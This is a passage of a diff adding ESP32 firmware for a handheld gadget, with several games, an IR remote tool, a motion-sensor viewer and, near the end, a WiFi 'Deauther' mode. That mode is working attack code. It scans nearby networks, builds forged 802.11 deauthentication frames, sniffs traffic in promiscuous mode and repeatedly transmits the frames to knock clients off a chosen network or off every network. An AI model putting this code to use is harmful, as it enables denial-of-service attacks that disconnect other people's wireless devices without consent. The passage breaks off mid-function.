+    case BTN_SELECT:
+      if(snakeDirection != 1) snakeDirection = 3;
+      break;
+    case BTN_BACK:
+      gameActive = false;
+      currentGame = GAME_SELECT;
+      break;
+  }
+}
+
+/* ==================== PONG GAME FUNCTIONS ==================== */
+void initPong() {
+  paddle1Y = 25;
+  paddle2Y = 25;
+  ballX = 64;
+  ballY = 32;
+  ballSpeedX = 2;
+  ballSpeedY = 2;
+  player1Score = 0;
+  player2Score = 0;
+  pongActive = true;
+}
+
+void updatePong() {
+  if(!pongActive) return;
+  
+  ballX += ballSpeedX;
+  ballY += ballSpeedY;
+  
+  if(ballY <= 0 || ballY >= 63) {
+    ballSpeedY = -ballSpeedY;
+  }
+  
+  if(ballX <= 10 && ballY >= paddle1Y && ballY <= paddle1Y + 15) {
+    ballSpeedX = -ballSpeedX;
+    ballX = 12;
+  }
+  
+  if(ballX >= 118 && ballY >= paddle2Y && ballY <= paddle2Y + 15) {
+    ballSpeedX = -ballSpeedX;
+    ballX = 116;
+  }
+  
+  if(ballX < 0) {
+    player2Score++;
+    ballX = 64;
+    ballY = 32;
+    ballSpeedX = 2;
+  }
+  
+  if(ballX > 128) {
+    player1Score++;
+    ballX = 64;
+    ballY = 32;
+    ballSpeedX = -2;
+  }
+  
+  if(ballY > paddle2Y + 7) {
+    paddle2Y += 2;
+  } else if(ballY < paddle2Y + 7) {
+    paddle2Y -= 2;
+  }
+  
+  if(paddle1Y < 0) paddle1Y = 0;
+  if(paddle1Y > 49) paddle1Y = 49;
+  if(paddle2Y < 0) paddle2Y = 0;
+  if(paddle2Y > 49) paddle2Y = 49;
+  
+  if(player1Score >= 5 || player2Score >= 5) {
+    pongActive = false;
+  }
+}
+
+void drawPong() {
+  display.clearDisplay();
+  
+  for(int i = 0; i < 64; i += 8) {
+    display.drawLine(64, i, 64, i + 4, SSD1306_WHITE);
+  }
+  
+  display.fillRect(5, paddle1Y, 5, 15, SSD1306_WHITE);
+  display.fillRect(118, paddle2Y, 5, 15, SSD1306_WHITE);
+  
+  display.fillRect(ballX - 2, ballY - 2, 4, 4, SSD1306_WHITE);
+  
+  display.setCursor(30, 55);
+  display.print(player1Score);
+  display.setCursor(90, 55);
+  display.print(player2Score);
+  
+  if(!pongActive) {
+    display.setCursor(30, 30);
+    if(player1Score >= 5) {
+      display.print("PLAYER WINS!");
+    } else {
+      display.print("AI WINS!");
+    }
+    display.setCursor(20, 45);
+    display.print("SEL to restart");
+  }
+  
+  display.display();
+}
+
+void handlePongControls(int pin) {
+  if(!pongActive) {
+    if(pin == BTN_SELECT) {
+      initPong();
+    }
+    return;
+  }
+  
+  switch(pin) {
+    case BTN_NEXT:
+    case BTN_RIGHT:
+      paddle1Y += 4;
+      break;
+    case BTN_SELECT:
+      paddle1Y -= 4;
+      break;
+    case BTN_LEFT:
+      ballSpeedX = (ballSpeedX > 0) ? 4 : -4;
+      break;
+    case BTN_BACK:
+      gameActive = false;
+      currentGame = GAME_SELECT;
+      break;
+  }
+  
+  if(paddle1Y < 0) paddle1Y = 0;
+  if(paddle1Y > 49) paddle1Y = 49;
+}
+
+/* ==================== TETRIS GAME FUNCTIONS ==================== */
+void initTetris() {
+  memset(tetrisGrid, 0, sizeof(tetrisGrid));
+  tetrisScore = 0;
+  tetrisGameOver = false;
+  spawnTetrisPiece();
+}
+
+void spawnTetrisPiece() {
+  int pieceType = random(0, 7);
+  memcpy(tetrisPiece, tetrominos[pieceType], sizeof(tetrisPiece));
+  tetrisPieceX = 3;
+  tetrisPieceY = 0;
+  
+  if(checkTetrisCollision()) {
+    tetrisGameOver = true;
+  }
+}
+
+bool checkTetrisCollision() {
+  for(int i = 0; i < 4; i++) {
+    for(int j = 0; j < 4; j++) {
+      if(tetrisPiece[j][i]) {
+        int x = tetrisPieceX + i;
+        int y = tetrisPieceY + j;
+        
+        if(x < 0 || x >= TETRIS_WIDTH || y >= TETRIS_HEIGHT) {
+          return true;
+        }
+        
+        if(y >= 0 && tetrisGrid[x][y]) {
+          return true;
+        }
+      }
+    }
+  }
+  return false;
+}
+
+void mergeTetrisPiece() {
+  for(int i = 0; i < 4; i++) {
+    for(int j = 0; j < 4; j++) {
+      if(tetrisPiece[j][i]) {
+        int x = tetrisPieceX + i;
+        int y = tetrisPieceY + j;
+        if(y >= 0 && y < TETRIS_HEIGHT) {
+          tetrisGrid[x][y] = true;
+        }
+      }
+    }
+  }
+  clearTetrisLines();
+  spawnTetrisPiece();
+}
+
+void clearTetrisLines() {
+  for(int y = TETRIS_HEIGHT - 1; y >= 0; y--) {
+    bool fullLine = true;
+    for(int x = 0; x < TETRIS_WIDTH; x++) {
+      if(!tetrisGrid[x][y]) {
+        fullLine = false;
+        break;
+      }
+    }
+    
+    if(fullLine) {
+      for(int ny = y; ny > 0; ny--) {
+        for(int x = 0; x < TETRIS_WIDTH; x++) {
+          tetrisGrid[x][ny] = tetrisGrid[x][ny-1];
+        }
+      }
+      y++;
+      tetrisScore += 100;
+    }
+  }
+}
+
+void rotateTetrisPiece() {
+  int rotated[4][4];
+  for(int i = 0; i < 4; i++) {
+    for(int j = 0; j < 4; j++) {
+      rotated[j][3-i] = tetrisPiece[i][j];
+    }
+  }
+  
+  int original[4][4];
+  memcpy(original, tetrisPiece, sizeof(tetrisPiece));
+  memcpy(tetrisPiece, rotated, sizeof(tetrisPiece));
+  
+  if(checkTetrisCollision()) {
+    memcpy(tetrisPiece, original, sizeof(tetrisPiece));
+  }
+}
+
+void updateTetris() {
+  if(tetrisGameOver) return;
+  
+  if(millis() - tetrisLastFall > tetrisFallDelay) {
+    tetrisPieceY++;
+    
+    if(checkTetrisCollision()) {
+      tetrisPieceY--;
+      mergeTetrisPiece();
+    }
+    
+    tetrisLastFall = millis();
+  }
+}
+
+void drawTetris() {
+  display.clearDisplay();
+  
+  display.drawRect(20, 0, 80, 64, SSD1306_WHITE);
+  
+  int cellSize = 8;
+  
+  for(int x = 0; x < TETRIS_WIDTH; x++) {
+    for(int y = 0; y < TETRIS_DISPLAY_HEIGHT; y++) {
+      if(tetrisGrid[x][y]) {
+        display.fillRect(21 + x * cellSize, y * cellSize, cellSize - 1, cellSize - 1, SSD1306_WHITE);
+      }
+    }
+  }
+  
+  for(int i = 0; i < 4; i++) {
+    for(int j = 0; j < 4; j++) {
+      if(tetrisPiece[j][i]) {
+        int x = tetrisPieceX + i;
+        int y = tetrisPieceY + j;
+        if(y >= 0 && y < TETRIS_DISPLAY_HEIGHT) {
+          display.drawRect(21 + x * cellSize, y * cellSize, cellSize - 1, cellSize - 1, SSD1306_WHITE);
+        }
+      }
+    }
+  }
+  
+  display.setCursor(5, 0);
+  display.print("Score:");
+  display.setCursor(5, 10);
+  display.print(tetrisScore);
+  
+  if(tetrisGameOver) {
+    display.setCursor(30, 30);
+    display.print("GAME OVER");
+  }
+  
+  display.display();
+}
+
+void handleTetrisControls(int pin) {
+  if(tetrisGameOver) {
+    if(pin == BTN_SELECT) {
+      initTetris();
+    }
+    return;
+  }
+  
+  int originalX = tetrisPieceX;
+  int originalY = tetrisPieceY;
+  
+  switch(pin) {
+    case BTN_RIGHT:
+      tetrisPieceX++;
+      if(checkTetrisCollision()) tetrisPieceX = originalX;
+      break;
+    case BTN_LEFT:
+      tetrisPieceX--;
+      if(checkTetrisCollision()) tetrisPieceX = originalX;
+      break;
+    case BTN_NEXT:
+      tetrisPieceY++;
+      if(checkTetrisCollision()) {
+        tetrisPieceY--;
+        mergeTetrisPiece();
+      }
+      tetrisLastFall = millis();
+      break;
+    case BTN_SELECT:
+      rotateTetrisPiece();
+      break;
+    case BTN_BACK:
+      gameActive = false;
+      currentGame = GAME_SELECT;
+      break;
+  }
+}
+
+/* ==================== FLAPPY BIRD FUNCTIONS ==================== */
+void initFlappy() {
+  flappyY = 32;
+  flappyVelocity = 0;
+  obstacleX = 128;
+  obstacleHeight = random(15, 40);
+  flappyGameOver = false;
+  flappyScore = 0;
+}
+
+void updateFlappy() {
+  if(flappyGameOver) return;
+  
+  flappyVelocity += gravity;
+  flappyY += flappyVelocity;
+  
+  obstacleX -= 3;
+  
+  if(obstacleX < -20) {
+    obstacleX = 128;
+    obstacleHeight = random(15, 40);
+    flappyScore++;
+  }
+  
+  if(flappyY < 0 || flappyY > 64) {
+    flappyGameOver = true;
+  }
+  
+  if(obstacleX >= 20 && obstacleX <= 40) {
+    if(flappyY < obstacleHeight || flappyY > obstacleHeight + obstacleGap) {
+      flappyGameOver = true;
+    }
+  }
+}
+
+void drawFlappy() {
+  display.clearDisplay();
+  
+  display.fillCircle(30, flappyY, 3, SSD1306_WHITE);
+  
+  display.fillRect(obstacleX, 0, 10, obstacleHeight, SSD1306_WHITE);
+  display.fillRect(obstacleX, obstacleHeight + obstacleGap, 10, 64 - (obstacleHeight + obstacleGap), SSD1306_WHITE);
+  
+  display.drawLine(0, 63, 128, 63, SSD1306_WHITE);
+  
+  display.setCursor(60, 5);
+  display.print("Score:");
+  display.print(flappyScore);
+  
+  if(flappyGameOver) {
+    display.setCursor(30, 30);
+    display.print("GAME OVER");
+    display.setCursor(25, 45);
+    display.print("SEL to restart");
+  }
+  
+  display.display();
+}
+
+void handleFlappyControls(int pin) {
+  if(flappyGameOver) {
+    if(pin == BTN_SELECT || pin == BTN_NEXT) {
+      initFlappy();
+    }
+    return;
+  }
+  
+  switch(pin) {
+    case BTN_SELECT:
+    case BTN_NEXT:
+    case BTN_RIGHT:
+      flappyVelocity = jumpPower;
+      break;
+    case BTN_LEFT:
+      flappyVelocity = jumpPower / 2;
+      break;
+    case BTN_BACK:
+      gameActive = false;
+      currentGame = GAME_SELECT;
+      break;
+  }
+}
+
+/* ==================== MAZE GAME FUNCTIONS ==================== */
+void initMaze() {
+  for(int x = 0; x < MAZE_WIDTH; x++) {
+    for(int y = 0; y < MAZE_HEIGHT; y++) {
+      mazeGrid[x][y] = (random(0, 10) < 3);
+    }
+  }
+  
+  mazePlayer.x = 0;
+  mazePlayer.y = 0;
+  mazeGrid[0][0] = false;
+  
+  mazeExit.x = MAZE_WIDTH - 1;
+  mazeExit.y = MAZE_HEIGHT - 1;
+  mazeGrid[MAZE_WIDTH - 1][MAZE_HEIGHT - 1] = false;
+  
+  mazeGameOver = false;
+  mazeMoves = 0;
+}
+
+void drawMaze() {
+  display.clearDisplay();
+  
+  int cellWidth = 128 / MAZE_WIDTH;
+  int cellHeight = 64 / MAZE_HEIGHT;
+  
+  for(int x = 0; x < MAZE_WIDTH; x++) {
+    for(int y = 0; y < MAZE_HEIGHT; y++) {
+      if(mazeGrid[x][y]) {
+        display.fillRect(x * cellWidth, y * cellHeight, 
+                        cellWidth - 1, cellHeight - 1, SSD1306_WHITE);
+      }
+    }
+  }
+  
+  display.drawRect(mazeExit.x * cellWidth, mazeExit.y * cellHeight,
+                  cellWidth - 1, cellHeight - 1, SSD1306_WHITE);
+  display.drawLine(mazeExit.x * cellWidth, mazeExit.y * cellHeight,
+                  (mazeExit.x + 1) * cellWidth - 1, (mazeExit.y + 1) * cellHeight - 1, SSD1306_WHITE);
+  display.drawLine((mazeExit.x + 1) * cellWidth - 1, mazeExit.y * cellHeight,
+                  mazeExit.x * cellWidth, (mazeExit.y + 1) * cellHeight - 1, SSD1306_WHITE);
+  
+  display.fillCircle(mazePlayer.x * cellWidth + cellWidth/2,
+                     mazePlayer.y * cellHeight + cellHeight/2,
+                     3, SSD1306_WHITE);
+  
+  display.setCursor(0, 55);
+  display.print("Moves:");
+  display.print(mazeMoves);
+  
+  if(mazeGameOver) {
+    display.setCursor(30, 30);
+    display.print("YOU WIN!");
+    display.setCursor(20, 45);
+    display.print("SEL to replay");
+  }
+  
+  display.display();
+}
+
+void handleMazeControls(int pin) {
+  if(mazeGameOver) {
+    if(pin == BTN_SELECT) {
+      initMaze();
+    }
+    return;
+  }
+  
+  Position newPos = mazePlayer;
+  
+  switch(pin) {
+    case BTN_RIGHT:
+      newPos.x++;
+      break;
+    case BTN_LEFT:
+      newPos.x--;
+      break;
+    case BTN_NEXT:
+      newPos.y++;
+      break;
+    case BTN_SELECT:
+      newPos.y--;
+      break;
+    case BTN_BACK:
+      gameActive = false;
+      currentGame = GAME_SELECT;
+      return;
+    default:
+      return;
+  }
+  
+  if(newPos.x >= 0 && newPos.x < MAZE_WIDTH &&
+     newPos.y >= 0 && newPos.y < MAZE_HEIGHT &&
+     !mazeGrid[newPos.x][newPos.y]) {
+    mazePlayer = newPos;
+    mazeMoves++;
+    
+    if(mazePlayer.x == mazeExit.x && mazePlayer.y == mazeExit.y) {
+      mazeGameOver = true;
+    }
+  }
+}
+
+/* ==================== IR REMOTE FUNCTIONS ==================== */
+void initIRMode() {
+  irState = IR_IDLE;
+  irMenuIndex = 0;
+  irSendIndex = 0;
+  irBlastActive = false;
+}
+
+void handleIRSelect() {
+  if(irState == IR_IDLE) {
+    switch(irMenuIndex) {
+      case 0: startLearnIR(); break;
+      case 1: startSendStored(); break;
+      case 2: sendRandomIR(); break;
+      case 3: startBlastIR(); break;
+      case 4: 
+        irCodeCount = 0; 
+        for(int i = 0; i < MAX_CODES; i++) irCodes[i] = 0; 
+        showMessage("IR Codes Cleared"); 
+        delay(500); 
+        break;
+    }
+  } else if(irState == IR_SEND_STORED) {
+    if(irCodeCount > 0) {
+      irsend.sendNEC(irCodes[irSendIndex], 32);
+      showMessage("Sent!", "0x" + String(irCodes[irSendIndex], HEX));
+      delay(500);
+    }
+  }
+}
+
+void displayIRScreen() {
+  display.clearDisplay();
+  display.setCursor(0, 0);
+  
+  if(irState == IR_IDLE) {
+    display.println("== IR Tools ==");
+    display.drawLine(0, 10, 128, 10, SSD1306_WHITE);
+    
+    for(int i = 0; i < irMenuCount; i++) {
+      display.setCursor(0, 14 + i * 10);
+      if(i == irMenuIndex) {
+        display.print("> ");
+      } else {
+        display.print("  ");
+      }
+      display.println(irMenuItems[i]);
+    }
+    
+    display.setCursor(80, 55);
+    display.print("Codes:");
+    display.print(irCodeCount);
+    
+  } else if(irState == IR_LEARN) {
+    processLearnIR();
+  } else if(irState == IR_SEND_STORED) {
+    processSendStored();
+  } else if(irState == IR_BLAST) {
+    processBlastIR();
+  }
+}
+
+void startLearnIR() { 
+  irState = IR_LEARN; 
+  irLearnStart = millis(); 
+  showMessage("Learning IR...", "Press remote key", "BACK to cancel"); 
+}
+
+void processLearnIR() {
+  if(irrecv.decode(&results)) {
+    if(irCodeCount < MAX_CODES) { 
+      irCodes[irCodeCount++] = results.value; 
+      showMessage("Code Saved", "#" + String(irCodeCount), "0x" + String(results.value, HEX)); 
+    } else {
+      showMessage("Memory Full");
+    }
+    irrecv.resume(); 
+    delay(1000); 
+    irState = IR_IDLE;
+  } else if(millis() - irLearnStart > 10000) { 
+    showMessage("Timeout"); 
+    delay(500); 
+    irState = IR_IDLE; 
+  }
+}
+
+void startSendStored() { 
+  if(irCodeCount == 0) { 
+    showMessage("No stored codes"); 
+    delay(500); 
+    return; 
+  } 
+  irState = IR_SEND_STORED; 
+  irSendIndex = 0; 
+}
+
+void processSendStored() {
+  showMessage("Stored #" + String(irSendIndex + 1), 
+              "0x" + String(irCodes[irSendIndex], HEX), 
+              "NEXT=Next SEL=Send");
+}
+
+void sendRandomIR() { 
+  uint32_t code = random(0x10000000, 0xFFFFFFFF); 
+  irsend.sendNEC(code, 32); 
+  showMessage("Random Sent", "0x" + String(code, HEX)); 
+  delay(500); 
+}
+
+void startBlastIR() { 
+  irBlastActive = true; 
+  irBlastCount = 0; 
+  irState = IR_BLAST; 
+}
+
+void processBlastIR() {
+  if(!irBlastActive) { 
+    irState = IR_IDLE; 
+    return; 
+  }
+  
+  if(irBlastCount < 10) {
+    uint32_t code = random(0x10000000, 0xFFFFFFFF);
+    irsend.sendNEC(code, 32);
+    
+    display.clearDisplay(); 
+    display.setCursor(0, 0); 
+    display.println("Blast Mode");
+    display.print("Sending "); 
+    display.print(irBlastCount + 1); 
+    display.println("/10");
+    
+    display.drawRect(10, 30, 108, 10, SSD1306_WHITE);
+    int progress = map(irBlastCount + 1, 0, 10, 0, 106);
+    display.fillRect(11, 31, progress, 8, SSD1306_WHITE);
+    
+    display.setCursor(0, 50);
+    display.println("BACK to stop");
+    display.display();
+    
+    irBlastCount++; 
+    delay(300);
+  } else { 
+    irBlastActive = false; 
+    showMessage("Blast Finished"); 
+    delay(500); 
+    irState = IR_IDLE; 
+  }
+}
+
+/* ==================== MPU6050 FUNCTIONS ==================== */
+void initMPUMode() {
+  if(!mpuPresent) {
+    showPopup("MPU6050 not found!", 2000);
+    currentMode = MODE_SELECTOR;
+    currentScreen = SCR_MODE_SELECT;
+    return;
+  }
+  
+  mpuSelection = 0;
+  lastMPURead = 0;
+}
+
+void readMPU() {
+  if(!mpuPresent) return;
+  
+  sensors_event_t a, g, temp;
+  mpu.getEvent(&a, &g, &temp);
+  
+  if(mpuCalibrated) {
+    ax = a.acceleration.x - accelOffsetX;
+    ay = a.acceleration.y - accelOffsetY;
+    az = a.acceleration.z - accelOffsetZ;
+    gx = g.gyro.x - gyroOffsetX;
+    gy = g.gyro.y - gyroOffsetY;
+    gz = g.gyro.z - gyroOffsetZ;
+  } else {
+    ax = a.acceleration.x;
+    ay = a.acceleration.y;
+    az = a.acceleration.z;
+    gx = g.gyro.x;
+    gy = g.gyro.y;
+    gz = g.gyro.z;
+  }
+  
+  temperature = temp.temperature;
+}
+
+void calibrateMPU() {
+  if(!mpuPresent) return;
+  
+  display.clearDisplay();
+  display.setCursor(20, 10);
+  display.println("Calibrating...");
+  display.drawRect(10, 30, 108, 10, SSD1306_WHITE);
+  display.display();
+  
+  const int numSamples = 50;
+  float sumAx = 0, sumAy = 0, sumAz = 0;
+  float sumGx = 0, sumGy = 0, sumGz = 0;
+  
+  sensors_event_t a, g, temp;
+  
+  for(int i = 0; i < numSamples; i++) {
+    mpu.getEvent(&a, &g, &temp);
+    sumAx += a.acceleration.x;
+    sumAy += a.acceleration.y;
+    sumAz += a.acceleration.z;
+    sumGx += g.gyro.x;
+    sumGy += g.gyro.y;
+    sumGz += g.gyro.z;
+    
+    if(i % 5 == 0) {
+      int progress = map(i, 0, numSamples, 0, 106);
+      display.fillRect(11, 31, progress, 8, SSD1306_WHITE);
+      display.display();
+    }
+    delay(5);
+  }
+  
+  accelOffsetX = sumAx / numSamples;
+  accelOffsetY = sumAy / numSamples;
+  accelOffsetZ = (sumAz / numSamples) - 9.81;
+  gyroOffsetX = sumGx / numSamples;
+  gyroOffsetY = sumGy / numSamples;
+  gyroOffsetZ = sumGz / numSamples;
+  
+  mpuCalibrated = true;
+  
+  display.clearDisplay();
+  display.setCursor(20, 30);
+  display.println("Calibration done!");
+  display.display();
+  delay(500);
+}
+
+void handleMPUSelect() {
+  switch(mpuScreen) {
+    case MPU_MAIN:
+      if(mpuSelection == 0) {
+        mpuScreen = MPU_ACCEL;
+        mpuSelection = 0;
+        lastMPURead = 0;
+        showPopup("Accelerometer", 300);
+      } else if(mpuSelection == 1) {
+        mpuScreen = MPU_GYRO;
+        mpuSelection = 0;
+        lastMPURead = 0;
+        showPopup("Gyroscope", 300);
+      } else if(mpuSelection == 2) {
+        mpuScreen = MPU_TEMP;
+        mpuSelection = 0;
+        lastMPURead = 0;
+        showPopup("Temperature", 300);
+      } else if(mpuSelection == 3) {
+        mpuScreen = MPU_CALIBRATE;
+        mpuSelection = 0;
+      } else if(mpuSelection == 4) {
+        navigateBack();
+      }
+      break;
+      
+    case MPU_CALIBRATE:
+      if(mpuSelection == 0) {
+        calibrateMPU();
+      }
+      break;
+      
+    default:
+      break;
+  }
+}
+
+void displayMPUScreen() {
+  if(mpuPresent && (millis() - lastMPURead > 20 || lastMPURead == 0)) {
+    readMPU();
+    lastMPURead = millis();
+  }
+  
+  display.clearDisplay();
+  display.setTextSize(1);
+  display.setTextColor(SSD1306_WHITE);
+  
+  switch(mpuScreen) {
+    case MPU_MAIN: {
+      display.setCursor(0, 0);
+      display.println("MPU6050 Sensor");
+      display.drawLine(0, 10, 128, 10, SSD1306_WHITE);
+      
+      if(mpuSelection < scrollTop) scrollTop = mpuSelection;
+      if(mpuSelection >= scrollTop + VISIBLE_ITEMS) scrollTop = mpuSelection - VISIBLE_ITEMS + 1;
+      
+      for(int i = 0; i < VISIBLE_ITEMS; i++) {
+        int itemIndex = scrollTop + i;
+        if(itemIndex >= mpuMainCount) break;
+        int y = 14 + i * 10;
+        
+        if(itemIndex == mpuSelection) {
+          display.fillRect(0, y-1, 128, 10, SSD1306_WHITE);
+          display.setTextColor(SSD1306_BLACK);
+          display.setCursor(2, y);
+          display.print("> ");
+          display.print(mpuMainItems[itemIndex]);
+          display.setTextColor(SSD1306_WHITE);
+        } else {
+          display.setCursor(2, y);
+          display.print("  ");
+          display.print(mpuMainItems[itemIndex]);
+        }
+      }
+      
+      display.setCursor(90, 55);
+      if(mpuPresent) {
+        if(mpuCalibrated) display.print("Cal");
+        else display.print("OK");
+      } else {
+        display.print("Error");
+      }
+      break;
+    }
+    
+    case MPU_ACCEL: {
+      display.fillRect(0, 0, 128, 10, SSD1306_WHITE);
+      display.setTextColor(SSD1306_BLACK);
+      display.setCursor(20, 1);
+      display.print("ACCELEROMETER");
+      display.setTextColor(SSD1306_WHITE);
+      display.drawLine(0, 11, 128, 11, SSD1306_WHITE);
+      
+      display.setCursor(0, 15);
+      display.print("X: "); 
+      display.setCursor(30, 15);
+      display.print(ax, 1);
+      display.print(" m/s");
+      
+      display.setCursor(0, 25);
+      display.print("Y: "); 
+      display.setCursor(30, 25);
+      display.print(ay, 1);
+      display.print(" m/s");
+      
+      display.setCursor(0, 35);
+      display.print("Z: "); 
+      display.setCursor(30, 35);
+      display.print(az, 1);
+      display.print(" m/s");
+      
+      float total = abs(ax) + abs(ay) + abs(az);
+      int barLength = map(constrain(total, 0, 30), 0, 30, 0, 100);
+      
+      display.drawRect(10, 48, 108, 8, SSD1306_WHITE);
+      display.fillRect(11, 49, constrain(barLength, 0, 106), 6, SSD1306_WHITE);
+      
+      display.setCursor(0, 58);
+      display.print("BACK to menu");
+      break;
+    }
+    
+    case MPU_GYRO: {
+      display.fillRect(0, 0, 128, 10, SSD1306_WHITE);
+      display.setTextColor(SSD1306_BLACK);
+      display.setCursor(25, 1);
+      display.print("GYROSCOPE");
+      display.setTextColor(SSD1306_WHITE);
+      display.drawLine(0, 11, 128, 11, SSD1306_WHITE);
+      
+      display.setCursor(0, 15);
+      display.print("X: "); 
+      display.setCursor(30, 15);
+      display.print(gx, 1);
+      display.print(" rad/s");
+      
+      display.setCursor(0, 25);
+      display.print("Y: "); 
+      display.setCursor(30, 25);
+      display.print(gy, 1);
+      display.print(" rad/s");
+      
+      display.setCursor(0, 35);
+      display.print("Z: "); 
+      display.setCursor(30, 35);
+      display.print(gz, 1);
+      display.print(" rad/s");
+      
+      display.setCursor(0, 58);
+      display.print("BACK to menu");
+      break;
+    }
+    
+    case MPU_TEMP: {
+      display.fillRect(0, 0, 128, 10, SSD1306_WHITE);
+      display.setTextColor(SSD1306_BLACK);
+      display.setCursor(20, 1);
+      display.print("TEMPERATURE");
+      display.setTextColor(SSD1306_WHITE);
+      display.drawLine(0, 11, 128, 11, SSD1306_WHITE);
+      
+      display.setCursor(0, 20);
+      display.print(temperature, 1); 
+      display.print(" C");
+      
+      display.setCursor(0, 35);
+      display.print(temperature * 1.8 + 32, 1); 
+      display.print(" F");
+      
+      int barTemp = map(constrain(temperature, 0, 50), 0, 50, 0, 100);
+      display.drawRect(10, 48, 108, 8, SSD1306_WHITE);
+      display.fillRect(11, 49, constrain(barTemp, 0, 106), 6, SSD1306_WHITE);
+      
+      display.setCursor(0, 58);
+      display.print("BACK to menu");
+      break;
+    }
+    
+    case MPU_CALIBRATE: {
+      display.setCursor(0, 0);
+      display.println("Calibration");
+      display.drawLine(0, 10, 128, 10, SSD1306_WHITE);
+      
+      if(mpuCalibrated) {
+        display.setCursor(0, 20);
+        display.println("Status: Calibrated");
+        display.setCursor(0, 35);
+        
+        if(mpuSelection == 0) {
+          display.fillRect(0, 33, 128, 10, SSD1306_WHITE);
+          display.setTextColor(SSD1306_BLACK);
+          display.setCursor(2, 35);
+          display.print("> Press SELECT to");
+          display.setTextColor(SSD1306_WHITE);
+        } else {
+          display.setCursor(2, 35);
+          display.print("  Press SELECT to");
+        }
+        
+        display.setCursor(2, 45);
+        display.print("  recalibrate");
+      } else {
+        display.setCursor(0, 20);
+        display.println("Status: Not Calibrated");
+        display.setCursor(0, 35);
+        
+        if(mpuSelection == 0) {
+          display.fillRect(0, 33, 128, 10, SSD1306_WHITE);
+          display.setTextColor(SSD1306_BLACK);
+          display.setCursor(2, 35);
+          display.print("> Press SELECT to");
+          display.setTextColor(SSD1306_WHITE);
+        } else {
+          display.setCursor(2, 35);
+          display.print("  Press SELECT to");
+        }
+        
+        display.setCursor(2, 45);
+        display.print("  calibrate");
+      }
+      
+      display.setCursor(0, 58);
+      display.print("BACK to menu");
+      break;
+    }
+  }
+}
+
+/* ==================== DEAUTHER FUNCTIONS ==================== */
+void initDeauthMode() {
+  cursor = 0;
+  scrollTop = 0;
+  selectedNetwork = 0;
+  WiFi.mode(WIFI_AP);
+  WiFi.softAP(AP_SSID, AP_PASS);
+  server.begin();
+  scanNetworks();
+}
+
+void scanNetworks() {
+  isScanning = true;
+  display.clearDisplay();
+  display.setCursor(10, 20);
+  display.print("Scanning WiFi...");
+  display.display();
+  
+  WiFi.scanDelete();
+  wifiCount = WiFi.scanNetworks();
+  if(wifiCount > MAX_NETWORKS) wifiCount = MAX_NETWORKS;
+  
+  for(int i = 0; i < wifiCount; i++) {
+    wifiSSID[i] = WiFi.SSID(i);
+    if(wifiSSID[i].length() == 0) {
+      wifiSSID[i] = "Hidden Network";
+    }
+    wifiBSSID[i] = WiFi.BSSIDstr(i);
+    wifiChannels[i] = WiFi.channel(i);
+    wifiRSSI[i] = WiFi.RSSI(i);
+  }
+  
+  isScanning = false;
+  selectedNetwork = 0;
+}
+
+void initDeauthFrame() {
+  memset(&deauth_frame, 0, sizeof(deauth_frame));
+  deauth_frame.frame_control[0] = 0xC0;
+  deauth_frame.frame_control[1] = 0x00;
+  deauth_frame.reason = 1;
+  uint8_t broadcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+  memcpy(deauth_frame.station, broadcast, 6);
+}
+
+void IRAM_ATTR sniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
+  const wifi_promiscuous_pkt_t *raw_packet = (wifi_promiscuous_pkt_t *)buf;
+  const mac_hdr_t *mac_header = (mac_hdr_t *)raw_packet->payload;
+
+  if (deauth_type == DEAUTH_TYPE_SINGLE) {
+    uint8_t targetBSSID[6];
+    sscanf(wifiBSSID[selectedNetwork].c_str(), 
+           "%02x:%02x:%02x:%02x:%02x:%02x", 
+           &targetBSSID[0], &targetBSSID[1], &targetBSSID[2],
+           &targetBSSID[3], &targetBSSID[4], &targetBSSID[5]);
+    
+    if (memcmp(mac_header->bssid, targetBSSID, 6) == 0) {
+      memcpy(deauth_frame.station, mac_header->src, 6);
+      memcpy(deauth_frame.sender, mac_header->bssid, 6);
+      memcpy(deauth_frame.access_point, mac_header->bssid, 6);
+      
+      for (int i = 0; i < NUM_FRAMES_PER_DEAUTH; i++) {
+        esp_wifi_80211_tx(WIFI_IF_AP, &deauth_frame, sizeof(deauth_frame), false);
+      }
+      eliminated_stations++;
+    }
+  } else {
+    if ((memcmp(mac_header->dest, mac_header->bssid, 6) == 0) && 
+        (memcmp(mac_header->dest, "\xFF\xFF\xFF\xFF\xFF\xFF", 6) != 0)) {
+      memcpy(deauth_frame.station, mac_header->src, 6);
+      memcpy(deauth_frame.access_point, mac_header->dest, 6);
+      memcpy(deauth_frame.sender, mac_header->dest, 6);
+      
+      for (int i = 0; i < NUM_FRAMES_PER_DEAUTH; i++) {
+        esp_wifi_80211_tx(WIFI_IF_STA, &deauth_frame, sizeof(deauth_frame), false);
+      }
+      eliminated_stations++;
+    }
+  }
+}
+
+void startDeauth(int network_index, int attack_type, uint16_t reason) {
+  eliminated_stations = 0;
+  deauth_type = attack_type;
+  deauth_frame.reason = reason;
+  initDeauthFrame();
+
+  if (deauth_type == DEAUTH_TYPE_SINGLE && network_index < wifiCount) {
+    WiFi.softAP(AP_SSID, AP_PASS, wifiChannels[network_index]);
+    uint8_t targetBSSID[6];
+    sscanf(wifiBSSID[network_index].c_str(), 
+           "%02x:%02x:%02x:%02x:%02x:%02x", 
+           &targetBSSID[0], &targetBSSID[1], &targetBSSID[2],
+           &targetBSSID[3], &targetBSSID[4], &targetBSSID[5]);
+    memcpy(deauth_frame.access_point, targetBSSID, 6);
+    memcpy(deauth_frame.sender, targetBSSID, 6);
+  } else {
+    WiFi.softAPdisconnect();
+    WiFi.mode(WIFI_MODE_STA);
+  }
+
+  esp_wifi_set_promiscuous(true);
+  esp_wifi_set_promiscuous_filter(&filt);
+  esp_wifi_set_promiscuous_rx_cb(&sniffer);
+  
+  deauth_active = true;
+}
+
+void stopDeauth() {
+  esp_wifi_set_promiscuous(false);
+  deauth_active = false;
+  
+  WiFi.mode(WIFI_MODE_AP);
+  WiFi.softAP(AP_SSID, AP_PASS);
+}
+
+void handleDeauthSelect() {
+  switch(currentScreen) {
+    case SCR_DEAUTH_MAIN:
+      if(cursor == 0) {
+        currentScreen = SCR_DEAUTH_WIFI;
+        cursor = 0;
+      } else if(cursor == 1) {
+        currentScreen = SCR_DEAUTH_STATUS;
+      } else if(cursor == 2) {
+        currentScreen = SCR_DEAUTH_SETTINGS;
+      }
+      break;
+      
+    case SCR_DEAUTH_WIFI:
+      if(cursor == 0) {
+        scanNetworks();
+        showPopup("Scan Complete!");
+      } else if(cursor == 1) {
